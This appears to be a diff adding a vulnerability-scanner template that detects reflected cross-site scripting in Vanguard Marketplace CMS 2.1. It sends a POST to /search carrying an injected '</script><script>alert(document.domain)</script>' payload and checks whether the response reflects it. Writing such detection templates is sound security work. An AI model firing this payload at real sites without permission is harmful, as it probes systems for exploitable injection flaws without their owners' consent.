@@ -1,0 +1,36 @@
+id: vanguard-post-xss
+info:
+  name: Vanguard Marketplace CMS 2.1 - Cross-Site Scripting
+  severity: high
+  tags:
+  - vanguard
+  - xss
+  - packetstorm
+  - vuln
+requests:
+- raw:
+  - 'POST /search HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    phps_query=%3C%2Fscript%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - </script><script>alert(document.domain)</script>
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
